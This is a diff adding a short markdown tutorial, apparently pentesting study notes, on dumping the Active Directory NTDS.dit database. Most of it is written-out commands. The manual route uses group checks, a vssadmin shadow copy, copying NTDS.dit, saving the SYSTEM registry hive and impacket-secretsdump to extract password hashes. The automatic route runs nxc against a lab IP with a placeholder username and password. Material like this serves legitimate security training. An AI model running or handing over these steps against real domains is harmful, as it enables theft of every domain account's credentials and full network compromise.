@@ -1,0 +1,54 @@
+---
+title: "Attacking NTDS "
+---
+
+# Introduction
+
+The NTDS is the Active Directory database, so it contains all the information about Active Directory, especially password information. To be able to dump the NTDS database, we need a user who is a member of the Administrators group and the Domain Admins group, with administrative privileges. There are two ways to dump the NTDS database automatically or manually.
+
+# Manualy steps.
+
+1. To check if the user is member of domain admins and administrators groups
+
+```text
+ net localgroup
+ net user test_user
+```
+
+![Image](/images/image-26.png "Image")
+
+2. To create a snapshot of the C: drive, because we can't dump ntds, because it is always up and running.
+
+```text
+vssadmin CREATE SHADOW /For=C:
+```
+
+![Image](/images/image-27.png "Image")
+
+3. Copy the NTDS file from the snapshot
+
+```text
+cmd.exe /c copy snapshot_ID\Windows\NTDS\NTDS.dit c:path_to_copy
+```
+
+![Image](/images/image-28.png "Image")
+
+4. We need to download system file, because it decrypts the ntds file.
+
+```text
+  reg save hklm\system C:\system
+```
+
+5. Impacket-secretsdump to read all passwords and important information.
+
+```text
+impacket-secretsdump -ntds NTDS.dit -system SYSTEM LOCAL
+```
+
+# Automatically steps
+
+```text highlight={1}
+# We use nxc to dump and decrypt the ntds service.
+ nxc smb 10.129.201.57 -u 'username' -p 'password' --ntds
+ nxc smb 10.129.201.57 -u 'username' -p 'password' -M ntdsutil
+```
